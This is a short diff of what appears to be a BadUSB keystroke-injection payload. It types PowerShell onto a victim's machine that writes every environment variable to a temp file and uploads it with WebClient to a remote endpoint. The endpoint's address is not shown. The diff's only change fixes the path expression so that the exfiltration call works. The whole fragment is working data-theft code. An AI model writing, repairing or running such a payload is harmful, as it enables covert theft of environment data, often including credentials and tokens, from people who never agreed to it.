@@ -14,5 +14,5 @@ STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};Get-ChildItem
-STRING  Env:|Format-List|Out-File $env:TEMP\e.txt -Encoding utf8;UD $env:TEMP+'\e.txt'"
+STRING  Env:|Format-List|Out-File $env:TEMP\e.txt -Encoding utf8;UD ($env:TEMP+'\e.txt')"
 ENTER
